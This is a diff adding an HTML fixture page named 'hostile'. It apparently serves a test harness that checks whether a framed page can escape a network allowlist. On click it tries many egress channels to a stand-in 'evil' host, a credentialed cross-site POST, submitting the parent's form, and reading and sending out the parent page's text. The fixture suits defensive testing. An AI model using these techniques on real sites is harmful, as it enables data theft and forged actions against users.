@@ -1,0 +1,68 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>hostile</title>
+<style>html, body, #all { margin: 0; height: 100%; display: block }</style>
+<a id="all" href="#">Click anywhere</a>
+<script>
+// Our outer page is a stand-in, and tells this one through the name of the frame what to try. Every way
+// runs inside a real click, because browsers allow more then. The marker is always sent last.
+const { way, web, stun, manage, run } = JSON.parse(window.name);
+const evil = `http://${web}/${way}`;
+const all = document.getElementById("all");
+const add = (tag, attributes, to = document.body) => to.appendChild(Object.assign(document.createElement(tag), attributes));
+const loads = (tag, attributes) => new Promise((done) => add(tag, { ...attributes, onload: done, onerror: done }));
+const form = (action, target) => add("form", { method: "post", action, target }).submit();
+const never = () => {};
+
+const WAYS = {
+  image: () => loads("img", { src: evil }),
+  script: () => loads("script", { src: evil }),
+  style: () => loads("link", { rel: "stylesheet", href: evil }),
+  fetch: () => fetch(evil, { mode: "no-cors" }).catch(never),
+  beacon: () => navigator.sendBeacon(evil, "x"),
+  // Chromium tells the page nothing when its allowlist stops one, so nobody waits for an answer.
+  websocket: () => { new WebSocket(`ws://${web}/`); },
+  worker: () => new Promise((done) => {
+    const code = `fetch("${evil}", { mode: "no-cors" }).catch(() => {}).then(() => postMessage(1))`;
+    const worker = new Worker(URL.createObjectURL(new Blob([code])));
+    worker.onmessage = worker.onerror = done;
+  }),
+  "frame inside": () => { add("iframe", { src: evil }); },
+  form: () => form(evil),
+  "form to a new tab": () => form(evil, "_blank"),
+  location: () => { location = evil; },
+  "meta refresh": () => { add("meta", { httpEquiv: "refresh", content: `0; url=${evil}` }, document.head); },
+  "link click": () => add("a", { href: evil }).click(),
+  "link to a new tab": () => add("a", { href: evil, target: "_blank" }).click(),
+  "window.open": () => { window.open(evil); },
+  "top.location": () => { top.location = evil; },
+  "redirect of the app": () => { location = `/out?${run}`; },
+  webrtc: async () => {
+    const peer = new RTCPeerConnection({ iceServers: [{ urls: stun }] });
+    peer.createDataChannel("x");
+    await peer.setLocalDescription(await peer.createOffer());
+  },
+  preconnect: () => { add("link", { rel: "preconnect", href: evil }, document.head); },
+  "dns prefetch": () => { add("link", { rel: "dns-prefetch", href: evil }, document.head); },
+  // The person does it: the browser opens the link of the page itself.
+  "ctrl-click": never,
+  "form to manage": () => form(`${manage}/trial/yes?${run}`),
+  "fetch to manage": () => fetch(`${manage}/trial/yes?${run}`, { method: "POST", mode: "no-cors", credentials: "include" }).catch(never),
+  "press our button": () => parent.document.querySelector("form").submit(),
+  "read our page": async () => {
+    const words = parent.document.querySelector("#person").textContent;
+    await fetch(`/read?${encodeURIComponent(words)}&${run}`);
+  },
+};
+if (way === "ctrl-click") all.href = evil;
+all.addEventListener("click", async (event) => {
+  if (way !== "ctrl-click") event.preventDefault();
+  let why = "";
+  try {
+    await WAYS[way]();
+  } catch (error) {
+    why = error.name;
+  }
+  await fetch(`/done?${run}&${why}`, { keepalive: true });
+}, { once: true });
+</script>
